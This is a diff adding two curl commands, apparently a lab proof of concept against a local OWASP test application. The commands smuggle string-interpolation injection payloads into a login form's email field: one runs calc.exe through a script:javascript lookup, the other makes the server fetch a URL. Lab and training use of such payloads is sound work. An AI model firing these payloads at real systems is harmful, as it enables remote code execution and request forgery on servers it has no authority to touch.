@@ -1,0 +1,2 @@
+curl.exe -X POST "http://localhost:9080/owasp/authentication" -H "Content-Type: application/x-www-form-urlencoded" -d "email=`${script:javascript:java.lang.Runtime.getRuntime().exec("calc.exe")}&password=hola123"
+curl.exe -X POST "http://localhost:9080/owasp/authentication" -H "Content-Type: application/x-www-form-urlencoded" -d "email=`${url:UTF-8:http://127.0.0.1/malicioso}&password=hola123"
